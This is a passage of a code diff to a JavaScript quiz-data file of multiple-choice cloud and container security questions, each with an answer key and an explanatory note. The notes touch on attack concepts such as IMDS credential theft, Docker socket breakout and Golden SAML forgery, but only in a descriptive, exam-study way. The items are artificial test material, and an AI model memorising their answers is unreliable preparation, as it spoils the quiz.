+      "Setting a retention policy on the bucket",
+      "Assigning allAuthenticatedUsers access permissions to the bucket",
+      "Enabling uniform bucket-level access for one service account",
+      "Assigning the owner role only to the project administrator"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "In GCP, allAuthenticatedUsers grants access to anyone logged into ANY valid Google account worldwide, not just users in the target organization.",
+     "id_options": [
       "Security-as-a-Service (SECaaS)",
       "Public Cloud",
       "Cloud Security Posture Management (CSPM)",
       "Assigning allAuthenticatedUsers access permissions to the bucket"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "In GCP, allAuthenticatedUsers grants access to anyone logged into ANY valid Google account worldwide, not just users in the target organization."
+     ]
     },
     {
      "number": 45,
@@ -27519,14 +30127,20 @@ window.DESCRIPTION_SOURCE = {
       "What security solution category continuously monitors multi-cloud infrastructure to detect misconfigurations, compliance violations, and unhardened cloud resources?"
      ],
      "options": [
+      "Security Information and Event Management (SIEM)",
+      "Cloud Workload Protection Platform (CWPP)",
+      "Cloud Security Posture Management (CSPM)",
+      "Cloud Access Security Broker (CASB)"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "CSPM tools continuously audit cloud resource configurations against security standards and compliance baselines.",
+     "id_options": [
       "etcd",
       "Infrastructure-as-a-Service (IaaS)",
       "Cloud Security Posture Management (CSPM)",
       "Function-as-a-Service (FaaS)"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "CSPM tools continuously audit cloud resource configurations against security standards and compliance baselines."
+     ]
     },
     {
      "number": 46,
@@ -27535,14 +30149,20 @@ window.DESCRIPTION_SOURCE = {
       "What feature in AWS Virtual Private Cloud (VPC) acts as a stateless virtual firewall controlling inbound and outbound traffic at the subnet level?"
      ],
      "options": [
+      "Network Access Control List (NACL)",
+      "Internet Gateway",
+      "Route Table",
+      "Security Group"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "NACLs are stateless sub-net level firewalls in AWS VPCs that require explicit rules for both inbound and outbound traffic.",
+     "id_options": [
       "Running containers with User Namespaces enabled (--userns-remap)",
       "Identity-as-a-service",
       "Network Access Control List (NACL)",
       "etcd"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "NACLs are stateless sub-net level firewalls in AWS VPCs that require explicit rules for both inbound and outbound traffic."
+     ]
     },
     {
      "number": 47,
@@ -27551,14 +30171,20 @@ window.DESCRIPTION_SOURCE = {
       "What cloud architecture deployment model is shared by several organizations with common security, compliance, or mission requirements (e.g., joint military or university research facilities)?"
      ],
      "options": [
+      "Community Cloud",
+      "Private Cloud",
+      "Hybrid Cloud",
+      "Public Cloud"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Community Cloud infrastructure is shared among organizations that have shared concerns (mission, security requirements, compliance).",
+     "id_options": [
       "Function-as-a-Service (FaaS)",
       "Community Cloud",
       "Cloud Auditor",
       "Cloud Consumer"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Community Cloud infrastructure is shared among organizations that have shared concerns (mission, security requirements, compliance)."
+     ]
     },
     {
      "number": 48,
@@ -27567,14 +30193,20 @@ window.DESCRIPTION_SOURCE = {
       "What Docker runtime flag prevents a compromised container process from gaining root privileges on the host system even if the container user ID is 0?"
      ],
      "options": [
+      "Running containers with User Namespaces enabled (--userns-remap)",
+      "Using host networking mode (--network host)",
+      "Running containers with the --privileged flag",
+      "Mounting the Docker socket as read-only"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "User Namespaces (--userns-remap) maps container root (UID 0) to an unprivileged high-numbered UID on the host OS, preventing root host compromise.",
+     "id_options": [
       "Prowler",
       "Cloud carrier",
       "Running containers with User Namespaces enabled (--userns-remap)",
       "Community Cloud"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "User Namespaces (--userns-remap) maps container root (UID 0) to an unprivileged high-numbered UID on the host OS, preventing root host compromise."
+     ]
     },
     {
      "number": 49,
@@ -27583,14 +30215,20 @@ window.DESCRIPTION_SOURCE = {
       "In the Cloud Shared Responsibility Model, which party is responsible for operating system patching and firewall rule configuration in an Infrastructure as a Service (IaaS) deployment?"
      ],
      "options": [
+      "The Cloud Service Provider",
+      "The Customer",
+      "The Cloud Auditor",
+      "The Cloud Carrier"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "In IaaS (such as AWS EC2 or Azure VMs), the Cloud Service Provider (CSP) is responsible for physical datacenter security, hardware virtualization, and hypervisors. The customer retains full responsibility for the guest operating system, application software, network firewall rules (Security Groups), and user data.",
+     "id_options": [
       "Cloud auditor",
       "Infrastructure-as-a-Service (IaaS)",
       "Identity-as-a-Service (IDaaS)",
       "The Customer"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "In IaaS (such as AWS EC2 or Azure VMs), the Cloud Service Provider (CSP) is responsible for physical datacenter security, hardware virtualization, and hypervisors. The customer retains full responsibility for the guest operating system, application software, network firewall rules (Security Groups), and user data."
+     ]
     },
     {
      "number": 50,
@@ -27599,14 +30237,20 @@ window.DESCRIPTION_SOURCE = {
       "What cloud deployment model integrates on-premises private datacenter infrastructure with public cloud resources to support workload bursting and disaster recovery?"
      ],
      "options": [
+      "Private Cloud",
+      "Hybrid Cloud",
+      "Public Cloud",
+      "Community Cloud"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "A Hybrid Cloud bridges an organization's internal private cloud or physical datacenter with third-party public cloud environments (via VPN or dedicated links like AWS Direct Connect / Azure ExpressRoute), allowing organizations to retain sensitive workloads on-premises while bursting compute-heavy tasks into the public cloud.",
+     "id_options": [
       "Hybrid Cloud",
       "Scout Suite",
       "Cloud Auditor",
       "etcd"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "A Hybrid Cloud bridges an organization's internal private cloud or physical datacenter with third-party public cloud environments (via VPN or dedicated links like AWS Direct Connect / Azure ExpressRoute), allowing organizations to retain sensitive workloads on-premises while bursting compute-heavy tasks into the public cloud."
+     ]
     },
     {
      "number": 51,
@@ -28464,14 +31108,20 @@ window.DESCRIPTION_SOURCE = {
       "Which of the following is considered an exploit framework and has the ability to perform automated attacks on services, ports, applications and unpatched security flaws in a computer system?"
      ],
      "options": [
+      "Nmap",
+      "Maltego",
+      "Metasploit",
+      "Wireshark"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "The Metasploit Project is a computer security project that provides information about security vulnerabilities and aids in penetration testing and IDS signature development. It is owned by Boston, Massachusetts-based security company Rapid7. Its best-known sub-project is the open-source Metasploit Framework, a tool for developing and executing exploit code against a remote target machine.",
+     "id_options": [
       "Bypassing Isolation",
       "Tier-5: Hosts",
       "Metasploit",
       "Tier-1: Developer Machines"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "The Metasploit Project is a computer security project that provides information about security vulnerabilities and aids in penetration testing and IDS signature development. It is owned by Boston, Massachusetts-based security company Rapid7. Its best-known sub-project is the open-source Metasploit Framework, a tool for developing and executing exploit code against a remote target machine."
+     ]
     },
     {
      "number": 107,
@@ -28480,14 +31130,20 @@ window.DESCRIPTION_SOURCE = {
       "What critical security vulnerability is introduced when a developer mounts /var/run/docker.sock inside a running Docker container?"
      ],
      "options": [
+      "The host disables Docker image signature verification only.",
+      "Complete container breakout and root host takeover.",
+      "The container loses its network connectivity to other containers.",
+      "The container can no longer write to its own filesystem."
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "The UNIX domain socket /var/run/docker.sock is the control interface for the Docker daemon. Giving a container access to the host's Docker socket allows processes inside the container to execute Docker CLI API calls, create new privileged containers mounting the host's root filesystem (/), and achieve full host root compromise.",
+     "id_options": [
       "Dockerd",
       "Fortify WebInspect",
       "Complete container breakout and root host takeover.",
       "Docker Registries"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "The UNIX domain socket /var/run/docker.sock is the control interface for the Docker daemon. Giving a container access to the host's Docker socket allows processes inside the container to execute Docker CLI API calls, create new privileged containers mounting the host's root filesystem (/), and achieve full host root compromise."
+     ]
     },
     {
      "number": 108,
@@ -28496,14 +31152,20 @@ window.DESCRIPTION_SOURCE = {
       "What Linux kernel security feature is used by Docker to limit the maximum amount of CPU, memory, and disk I/O a container can consume to prevent resource exhaustion DoS?"
      ],
      "options": [
+      "Seccomp Profiles",
+      "AppArmor",
+      "Control Groups (cgroups)",
+      "Namespaces"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Linux containers rely on two foundational kernel mechanisms: Namespaces (which isolate process IDs, network interfaces, mounts, and user IDs) and Control Groups / cgroups (which meter, monitor, and enforce hardware resource limits like memory caps and CPU cycles).",
+     "id_options": [
       "Kubernetes",
       "Rest API",
       "Control Groups (cgroups)",
       "Self-healing"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Linux containers rely on two foundational kernel mechanisms: Namespaces (which isolate process IDs, network interfaces, mounts, and user IDs) and Control Groups / cgroups (which meter, monitor, and enforce hardware resource limits like memory caps and CPU cycles)."
+     ]
     },
     {
      "number": 109,
@@ -28512,14 +31174,20 @@ window.DESCRIPTION_SOURCE = {
       "What default TCP port is used by the Kubernetes API Server for administrative cluster control and authentication?"
      ],
      "options": [
+      "TCP Port 8080",
+      "TCP Port 6443",
+      "TCP Port 2379",
+      "TCP Port 10250"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "The Kubernetes API Server (kube-apiserver) listens on HTTPS port 6443. It acts as the central control plane gateway, validating and configuring data for pods, services, and replication controllers. Leaving this port unauthenticated or exposed to the public Internet permits unauthorized cluster takeover.",
+     "id_options": [
       "TCP Port 6443",
       "TCP Port 636",
       "TCP Port 443",
       "TCP Port 389"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "The Kubernetes API Server (kube-apiserver) listens on HTTPS port 6443. It acts as the central control plane gateway, validating and configuring data for pods, services, and replication controllers. Leaving this port unauthenticated or exposed to the public Internet permits unauthorized cluster takeover."
+     ]
     },
     {
      "number": 110,
@@ -28528,14 +31196,20 @@ window.DESCRIPTION_SOURCE = {
       "What key-value distributed database listening on TCP port 2379 stores all cluster state, configurations, and secrets in a Kubernetes deployment?"
      ],
      "options": [
+      "Consul",
+      "CoreDNS",
+      "Redis",
+      "etcd"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "etcd is the distributed, reliable key-value database underpinning Kubernetes. If an attacker gains unauthenticated access to port 2379, they can dump the entire cluster database, extracting all environment variables, service account tokens, and administrative credentials in plaintext.",
+     "id_options": [
       "Kube-controller-manager",
       "Metasploit",
       "etcd",
       "Container Breakout to the Host"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "etcd is the distributed, reliable key-value database underpinning Kubernetes. If an attacker gains unauthenticated access to port 2379, they can dump the entire cluster database, extracting all environment variables, service account tokens, and administrative credentials in plaintext."
+     ]
     },
     {
      "number": 111,
@@ -28544,14 +31218,20 @@ window.DESCRIPTION_SOURCE = {
       "What Kubernetes resource specifies how groups of pods are allowed to communicate with each other and with other network endpoints to enforce micro-segmentation?"
      ],
      "options": [
+      "NetworkPolicy",
+      "ResourceQuota",
+      "Ingress",
+      "ServiceAccount"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "By default, Kubernetes pods accept traffic from any source within the cluster (flat network). NetworkPolicies select pods using labels and define ingress/egress firewall rules enforced by the Container Network Interface (CNI) plugin (such as Calico or Cilium) to isolate microservices.",
+     "id_options": [
       "IPAM Drivers",
       "NetworkPolicy",
       "Container Breakout to the Host",
       "Fortify WebInspect"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "By default, Kubernetes pods accept traffic from any source within the cluster (flat network). NetworkPolicies select pods using labels and define ingress/egress firewall rules enforced by the Container Network Interface (CNI) plugin (such as Calico or Cilium) to isolate microservices."
+     ]
     },
     {
      "number": 112,
@@ -28853,14 +31533,20 @@ window.DESCRIPTION_SOURCE = {
       "What global account-level security setting in AWS automatically overrides all existing and future S3 bucket policies and Access Control Lists (ACLs) to prevent public internet access?"
      ],
      "options": [
-      "Man-in-the-cloud attack",
-      "lazys3",
-      "Aircrack-ng",
+      "S3 Object Lock",
+      "S3 Server Access Logging",
+      "S3 Versioning",
       "S3 Block Public Access"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "AWS S3 Block Public Access provides a four-point centralized safeguard: 1) BlockPublicAcls, 2) IgnorePublicAcls, 3) BlockPublicPolicy, and 4) RestrictPublicBuckets. Enabling this at the AWS Organization or account level guarantees that no individual developer can inadvertently expose a bucket to the public Internet."
+     "note": "AWS S3 Block Public Access provides a four-point centralized safeguard: 1) BlockPublicAcls, 2) IgnorePublicAcls, 3) BlockPublicPolicy, and 4) RestrictPublicBuckets. Enabling this at the AWS Organization or account level guarantees that no individual developer can inadvertently expose a bucket to the public Internet.",
+     "id_options": [
+      "Man-in-the-cloud attack",
+      "lazys3",
+      "Aircrack-ng",
+      "S3 Block Public Access"
+     ]
     },
     {
      "number": 132,
@@ -28869,14 +31555,20 @@ window.DESCRIPTION_SOURCE = {
       "What is the default permission status of newly created Amazon S3 buckets?"
      ],
      "options": [
+      "Readable by any authenticated AWS account by default.",
+      "Private by default (access is restricted exclusively to the bucket owner / account root).",
+      "Writable by all IAM users of every account by default.",
+      "Public read by default (anyone on the Internet can list the objects)."
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Every newly created S3 bucket has public access disabled by default. Leaks occur when administrators or CI/CD scripts misconfigure bucket ACLs (e.g., granting Read permissions to AuthenticatedUsers or AllUsers) or apply overly permissive resource policies (\"Principal\": \"*\").",
+     "id_options": [
       "Never code the applications and OS components to restrict access to shared resources",
       "Container (anonymous read access for containers and blobs)",
       "Wildcard Permission Policies (\"Action\": \"*\", \"Resource\": \"*\") attached to developer roles",
       "Private by default (access is restricted exclusively to the bucket owner / account root)."
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Every newly created S3 bucket has public access disabled by default. Leaks occur when administrators or CI/CD scripts misconfigure bucket ACLs (e.g., granting Read permissions to AuthenticatedUsers or AllUsers) or apply overly permissive resource policies (\"Principal\": \"*\")."
+     ]
     },
     {
      "number": 133,
@@ -28886,32 +31578,60 @@ window.DESCRIPTION_SOURCE = {
      ],
      "options": [
       "Container (anonymous read access for containers and blobs)",
-      "Never allow browser extensions to scan and terminate scripts",
-      "Private by default (access is restricted exclusively to the bucket owner / account root).",
-      "Do not enforce legal contracts in employee behavior policy"
+      "Shared Access Signature (time-limited token)",
+      "Private (no anonymous access)",
+      "Blob (anonymous read access for blobs only)"
      ],
      "correct_index": 0,
      "origin": "description",
-     "note": "The Azure Storage public access level named \"Container\": anyone can list all the blobs in the container and read them without logging in. \"Blob\" level allows reading but not listing; \"Private\" allows no anonymous access."
+     "note": "The Azure Storage public access level named \"Container\": anyone can list all the blobs in the container and read them without logging in. \"Blob\" level allows reading but not listing; \"Private\" allows no anonymous access.",
+     "id_options": [
+      "Container (anonymous read access for containers and blobs)",
+      "Never allow browser extensions to scan and terminate scripts",
+      "Private by default (access is restricted exclusively to the bucket owner / account root).",
+      "Do not enforce legal contracts in employee behavior policy"
+     ]
     },
     {
      "number": 134,
      "category": "Cloud Computing Threats",
      "stem": [
+      "What magic link-local IPv4 address is queried by cloud instances to access the Instance Metadata Service (IMDS) across AWS, Azure, and GCP?"
+     ],
+     "options": [
+      "169.254.169.254",
+      "127.0.0.1",
+      "192.168.0.1",
+      "10.0.0.254"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "The link-local address 169.254.169.254 is non-routable over the public Internet and accessible only by software executing locally on the virtual machine instance. It serves instance identity documents, network configurations, and IAM temporary role security credentials."
+    },
+    {
+     "number": 135,
+     "category": "Cloud Computing Threats",
+     "stem": [
       "What specific header is mandatory when making requests to the Azure Instance Metadata Service (IMDS) to prevent SSRF exploitation?"
      ],
      "options": [
+      "Metadata: true",
+      "Content-Type: application/imds",
+      "X-Forwarded-For: 127.0.0.1",
+      "Authorization: Basic admin"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Azure requires the HTTP request to include the header Metadata: true and rejects any request containing an X-Forwarded-For header. This prevents web application proxies and simple SSRF query injections from retrieving instance identity tokens.",
+     "id_options": [
       "Aircrack-ng",
       "Metadata: true",
       "lazys3",
       "Side-channel attacks"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Azure requires the HTTP request to include the header Metadata: true and rejects any request containing an X-Forwarded-For header. This prevents web application proxies and simple SSRF query injections from retrieving instance identity tokens."
+     ]
     },
     {
-     "number": 135,
+     "number": 136,
      "category": "Cloud Attack Countermeasures",
      "stem": [
       "Which of the following countermeasures helps security professionals to secure the cloud environment?"
@@ -28926,7 +31646,7 @@ window.DESCRIPTION_SOURCE = {
      "origin": "description"
     },
     {
-     "number": 136,
+     "number": 137,
      "category": "Cloud Attack Countermeasures",
      "stem": [
       "Which of the following countermeasures helps security teams protect the cloud environment against online threats?"
@@ -28941,7 +31661,7 @@ window.DESCRIPTION_SOURCE = {
      "origin": "description"
     },
     {
-     "number": 137,
+     "number": 138,
      "category": "Cloud Attack Countermeasures",
      "stem": [
       "Which of the following countermeasures helps administrators secure the cloud network from side-channel attacks?"
@@ -28956,7 +31676,7 @@ window.DESCRIPTION_SOURCE = {
      "origin": "description"
     },
     {
-     "number": 138,
+     "number": 139,
      "category": "Cloud Attack Countermeasures",
      "stem": [
       "Which of the following practices can make cloud infrastructure susceptible to man-in- the-cloud attacks?"
@@ -28971,7 +31691,7 @@ window.DESCRIPTION_SOURCE = {
      "origin": "description"
     },
     {
-     "number": 139,
+     "number": 140,
      "category": "Cloud Attack Countermeasures",
      "stem": [
       "Which of the following countermeasures helps security professionals secure the cloud network from cryptojacking attacks?"
@@ -28986,7 +31706,7 @@ window.DESCRIPTION_SOURCE = {
      "origin": "description"
     },
     {
-     "number": 140,
+     "number": 141,
      "category": "Cloud Attack Countermeasures",
      "stem": [
       "Which unsafe cloud practice leaves legal contracts out of enforcement in the employee behavior policy?"
@@ -29001,7 +31721,7 @@ window.DESCRIPTION_SOURCE = {
      "origin": "description"
     },
     {
-     "number": 141,
+     "number": 142,
      "category": "Cloud Attack Countermeasures",
      "stem": [
       "Which unsafe cloud practice keeps relevant logs and data hidden from customers at all times?"
@@ -29016,7 +31736,7 @@ window.DESCRIPTION_SOURCE = {
      "origin": "description"
     },
     {
-     "number": 142,
+     "number": 143,
      "category": "Cloud Attack Countermeasures",
      "stem": [
       "Which unsafe cloud practice lets users, applications, and services share credentials?"
@@ -29031,7 +31751,7 @@ window.DESCRIPTION_SOURCE = {
      "origin": "description"
     },
     {
-     "number": 143,
+     "number": 144,
      "category": "Cloud Attack Countermeasures",
      "stem": [
       "Which unsafe cloud policy withholds applicable logs and data from customers?"
@@ -29046,7 +31766,7 @@ window.DESCRIPTION_SOURCE = {
      "origin": "description"
     },
     {
-     "number": 144,
+     "number": 145,
      "category": "Cloud Attack Countermeasures",
      "stem": [
       "Which unsafe cloud practice never informs customers about infrastructure and firewall details?"
@@ -29061,7 +31781,7 @@ window.DESCRIPTION_SOURCE = {
      "origin": "description"
     },
     {
-     "number": 145,
+     "number": 146,
      "category": "Cloud Attack Countermeasures",
      "stem": [
       "Which unsafe cloud design omits a virtual firewall in the server backend?"
@@ -29076,7 +31796,7 @@ window.DESCRIPTION_SOURCE = {
      "origin": "description"
     },
     {
-     "number": 146,
+     "number": 147,
      "category": "Cloud Attack Countermeasures",
      "stem": [
       "Which unsafe cloud practice skips random encryption and decryption?"
@@ -29091,7 +31811,7 @@ window.DESCRIPTION_SOURCE = {
      "origin": "description"
     },
     {
-     "number": 147,
+     "number": 148,
      "category": "Cloud Attack Countermeasures",
      "stem": [
       "Which unsafe practice never writes applications and OS code to restrict access to shared resources?"
@@ -29106,7 +31826,7 @@ window.DESCRIPTION_SOURCE = {
      "origin": "description"
     },
     {
-     "number": 148,
+     "number": 149,
      "category": "Cloud Attack Countermeasures",
      "stem": [
       "Which cloud protection watches employees for signs that synchronization tokens are being abused?"
@@ -29121,7 +31841,7 @@ window.DESCRIPTION_SOURCE = {
      "origin": "description"
     },
     {
-     "number": 149,
+     "number": 150,
      "category": "Cloud Attack Countermeasures",
      "stem": [
       "Which cloud protection places a security broker between users and cloud services?"
@@ -29136,7 +31856,7 @@ window.DESCRIPTION_SOURCE = {
      "origin": "description"
     },
     {
-     "number": 150,
+     "number": 151,
      "category": "Cloud Attack Countermeasures",
      "stem": [
       "Which cloud protection tightens the rules on when tokens expire?"
@@ -29151,7 +31871,7 @@ window.DESCRIPTION_SOURCE = {
      "origin": "description"
     },
     {
-     "number": 151,
+     "number": 152,
      "category": "Cloud Attack Countermeasures",
      "stem": [
       "Which unsafe practice forbids browser extensions that detect and stop malicious scripts?"
@@ -29166,7 +31886,7 @@ window.DESCRIPTION_SOURCE = {
      "origin": "description"
     },
     {
-     "number": 152,
+     "number": 153,
      "category": "Cloud Attack Countermeasures",
      "stem": [
       "Which unsafe practice refuses to block coin-mining URLs and blackhole them at the firewall?"
@@ -29181,7 +31901,7 @@ window.DESCRIPTION_SOURCE = {
      "origin": "description"
     },
     {
-     "number": 153,
+     "number": 154,
      "category": "Cloud Attack Countermeasures",
      "stem": [
       "Which flawed backup practice stores all three copies of the data in one location?"
@@ -29196,116 +31916,158 @@ window.DESCRIPTION_SOURCE = {
      "origin": "description"
     },
     {
-     "number": 154,
+     "number": 155,
      "category": "Cloud Attack Countermeasures",
      "stem": [
       "In Microsoft Azure, what access control mechanism assigns granular permissions (such as Owner, Contributor, Reader) to security principals at defined scopes (Management Group, Subscription, Resource Group, Resource)?"
      ],
      "options": [
+      "Azure Role-Based Access Control (Azure RBAC)",
+      "Azure Network Security Groups (NSG)",
+      "Azure Policy",
+      "Azure Key Vault Access Keys"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Azure RBAC enforces authorization across the Azure Resource Manager (ARM). Permissions are never assigned directly to individual users; instead, users, groups, or service principals are assigned pre-defined or custom roles bound to specific architectural scopes.",
+     "id_options": [
       "Golden SAML Attack",
       "Azure Role-Based Access Control (Azure RBAC)",
       "Service Account",
       "Harden the policies of token expiration"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Azure RBAC enforces authorization across the Azure Resource Manager (ARM). Permissions are never assigned directly to individual users; instead, users, groups, or service principals are assigned pre-defined or custom roles bound to specific architectural scopes."
-    },
-    {
-     "number": 155,
-     "category": "Cloud Attack Countermeasures",
-     "stem": [
-      "In Google Cloud Platform (GCP), what special identity represents a non-human workload account used by applications to authenticate and make authorized API calls?"
-     ],
-     "options": [
-      "Service Account",
-      "AWS CloudTrail",
-      "Pacu",
-      "Golden SAML Attack"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "A GCP Service Account is identified by an email address (e.g., app@project.iam.gserviceaccount.com). Applications running on Compute Engine or GKE assume the service account to access cloud APIs without embedding hardcoded user passwords into application code."
+     ]
     },
     {
      "number": 156,
      "category": "Cloud Attack Countermeasures",
      "stem": [
-      "What advanced cloud identity attack allows an attacker who compromised on-premises Active Directory Federation Services (AD FS) token-signing certificates to forge SAML assertions and access any cloud service as any user?"
+      "In Google Cloud Platform (GCP), what special identity represents a non-human workload account used by applications to authenticate and make authorized API calls?"
      ],
      "options": [
-      "Scout Suite",
-      "Prowler",
-      "Golden SAML Attack",
-      "Pacu"
+      "User Account",
+      "Service Account",
+      "Billing Account",
+      "Google Group"
      ],
-     "correct_index": 2,
+     "correct_index": 1,
      "origin": "description",
-     "note": "In a Golden SAML attack, the attacker steals the private token-signing certificate from an on-premises identity provider (AD FS). The attacker then signs custom SAML response tokens, impersonating any legitimate cloud user to cloud providers (AWS, Azure, M365) without interacting with the on-premises directory or triggering password prompts."
+     "note": "A GCP Service Account is identified by an email address (e.g., app@project.iam.gserviceaccount.com). Applications running on Compute Engine or GKE assume the service account to access cloud APIs without embedding hardcoded user passwords into application code.",
+     "id_options": [
+      "Service Account",
+      "AWS CloudTrail",
+      "Pacu",
+      "Golden SAML Attack"
+     ]
     },
     {
      "number": 157,
      "category": "Cloud Attack Countermeasures",
      "stem": [
-      "What open-source AWS exploitation framework developed by Rhino Security Labs allows penetration testers to automate privilege escalation, IAM enumeration, and data exfiltration within an AWS environment?"
+      "What advanced cloud identity attack allows an attacker who compromised on-premises Active Directory Federation Services (AD FS) token-signing certificates to forge SAML assertions and access any cloud service as any user?"
      ],
      "options": [
-      "AWS CloudTrail",
-      "Azure Role-Based Access Control (Azure RBAC)",
+      "Pass-the-Cookie Attack",
+      "Golden SAML Attack",
+      "Golden Ticket Attack",
+      "SAML XML Wrapping Attack"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "In a Golden SAML attack, the attacker steals the private token-signing certificate from an on-premises identity provider (AD FS). The attacker then signs custom SAML response tokens, impersonating any legitimate cloud user to cloud providers (AWS, Azure, M365) without interacting with the on-premises directory or triggering password prompts.",
+     "id_options": [
+      "Scout Suite",
+      "Prowler",
       "Golden SAML Attack",
       "Pacu"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Pacu is specifically designed for offensive AWS security testing (similar to Metasploit for cloud). It operates in modular phases (recon, privesc, persistence, lateral movement, exfiltration), automating attacks such as exploiting vulnerable Lambda functions and assuming misconfigured cross-account IAM roles."
+     ]
     },
     {
      "number": 158,
      "category": "Cloud Attack Countermeasures",
      "stem": [
-      "What open-source multi-cloud security auditing tool assesses AWS, Azure, GCP, and Alibaba Cloud environments against Center for Internet Security (CIS) benchmarks, producing interactive HTML reports?"
+      "What open-source AWS exploitation framework developed by Rhino Security Labs allows penetration testers to automate privilege escalation, IAM enumeration, and data exfiltration within an AWS environment?"
      ],
      "options": [
+      "MicroBurst",
+      "Pacu",
+      "Scout Suite",
+      "Prowler"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Pacu is specifically designed for offensive AWS security testing (similar to Metasploit for cloud). It operates in modular phases (recon, privesc, persistence, lateral movement, exfiltration), automating attacks such as exploiting vulnerable Lambda functions and assuming misconfigured cross-account IAM roles.",
+     "id_options": [
+      "AWS CloudTrail",
       "Azure Role-Based Access Control (Azure RBAC)",
       "Golden SAML Attack",
-      "AWS CloudTrail",
-      "Scout Suite"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Scout Suite is an open-source multi-cloud auditing tool developed by NCC Group. It queries cloud provider APIs to gather configuration data, evaluates settings against built-in security rules, and flags security risks (such as open security groups or unencrypted disks) in an interactive dashboard."
+      "Pacu"
+     ]
     },
     {
      "number": 159,
      "category": "Cloud Attack Countermeasures",
      "stem": [
-      "What open-source security tool specifically performs automated compliance auditing, incident response, and hardening checks against AWS, Azure, and GCP using CIS, NIST, and GDPR standards?"
+      "What open-source multi-cloud security auditing tool assesses AWS, Azure, GCP, and Alibaba Cloud environments against Center for Internet Security (CIS) benchmarks, producing interactive HTML reports?"
      ],
      "options": [
-      "Scout Suite",
+      "MicroBurst",
       "Pacu",
-      "Azure Role-Based Access Control (Azure RBAC)",
-      "Prowler"
+      "Trivy",
+      "Scout Suite"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "Prowler is a specialized command-line tool focused on automated cloud security assessments. It executes hundreds of automated checks covering IAM hygiene, S3 exposure, encryption states, logging configurations, and CIS Foundations Benchmarks."
+     "note": "Scout Suite is an open-source multi-cloud auditing tool developed by NCC Group. It queries cloud provider APIs to gather configuration data, evaluates settings against built-in security rules, and flags security risks (such as open security groups or unencrypted disks) in an interactive dashboard.",
+     "id_options": [
+      "Azure Role-Based Access Control (Azure RBAC)",
+      "Golden SAML Attack",
+      "AWS CloudTrail",
+      "Scout Suite"
+     ]
     },
     {
      "number": 160,
      "category": "Cloud Attack Countermeasures",
      "stem": [
+      "What open-source security tool specifically performs automated compliance auditing, incident response, and hardening checks against AWS, Azure, and GCP using CIS, NIST, and GDPR standards?"
+     ],
+     "options": [
+      "S3Scanner",
+      "kube-hunter",
+      "Prowler",
+      "Pacu"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Prowler is a specialized command-line tool focused on automated cloud security assessments. It executes hundreds of automated checks covering IAM hygiene, S3 exposure, encryption states, logging configurations, and CIS Foundations Benchmarks.",
+     "id_options": [
+      "Scout Suite",
+      "Pacu",
+      "Azure Role-Based Access Control (Azure RBAC)",
+      "Prowler"
+     ]
+    },
+    {
+     "number": 161,
+     "category": "Cloud Attack Countermeasures",
+     "stem": [
       "What AWS service continuously monitors and logs account activity across an AWS infrastructure, capturing API calls made via the Management Console, AWS SDKs, and command-line tools?"
      ],
      "options": [
+      "Amazon CloudWatch Metrics",
+      "Amazon Inspector",
+      "AWS CloudTrail",
+      "AWS Config"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "CloudTrail provides an immutable audit trail of all management and data plane API calls. Security analysts inspect CloudTrail event logs (e.g., ConsoleLogin, CreateUser, AssumeRole) to detect credential compromises, unauthorized resource modifications, and exfiltration attempts.",
+     "id_options": [
       "AWS CloudTrail",
       "Service Account",
       "Scout Suite",
       "Azure Role-Based Access Control (Azure RBAC)"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "CloudTrail provides an immutable audit trail of all management and data plane API calls. Security analysts inspect CloudTrail event logs (e.g., ConsoleLogin, CreateUser, AssumeRole) to detect credential compromises, unauthorized resource modifications, and exfiltration attempts."
+     ]
     }
    ]
   },
@@ -29925,14 +32687,20 @@ window.DESCRIPTION_SOURCE = {
       "In penetration testing terminology, what testing model provides the tester with zero prior knowledge of the target organization's internal architecture, simulating an external threat actor?"
      ],
      "options": [
+      "White-Box Testing (Crystal Testing)",
+      "Black-Box Testing (Blind Testing)",
+      "Announced Testing (Cooperative)",
